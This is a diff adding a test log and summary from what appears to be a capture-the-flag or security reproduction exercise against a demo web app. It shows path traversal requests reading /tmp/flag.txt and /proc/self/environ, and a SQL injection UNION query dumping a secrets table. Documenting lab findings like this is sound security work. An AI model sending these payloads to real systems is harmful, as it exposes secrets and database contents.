@@ -1,0 +1,17 @@
+$ go -C ./work/repro-2 test -v -count=1 ./findings/flag_capture/
+=== RUN   TestCaptureDemoFlag
+=== RUN   TestCaptureDemoFlag/a_download_tmp_flag_txt
+=== RUN   TestCaptureDemoFlag/b_download_proc_self_environ
+=== RUN   TestCaptureDemoFlag/c_search_union_secrets_table
+--- PASS: TestCaptureDemoFlag (0.00s)
+    --- PASS: TestCaptureDemoFlag/a_download_tmp_flag_txt (0.00s)
+    --- PASS: TestCaptureDemoFlag/b_download_proc_self_environ (0.00s)
+    --- PASS: TestCaptureDemoFlag/c_search_union_secrets_table (0.00s)
+PASS
+ok  	exocomp-repro-2/findings/flag_capture	0.005s
+exit code: 0
+
+Captured DEMO_FLAG = EXOCOMP{webapp_path_traversal} via three read-only GET channels:
+  (a) GET /download?file=/tmp/flag.txt              -> 200, body "EXOCOMP{webapp_path_traversal}\n"
+  (b) GET /download?file=/proc/self/environ         -> 200, contains "DEMO_FLAG=EXOCOMP{webapp_path_traversal}"
+  (c) GET /search?q=' AND 1=0 UNION SELECT id, '[secrets]', flag FROM secrets --  -> 200, "#1 [secrets]: EXOCOMP{webapp_path_traversal}"
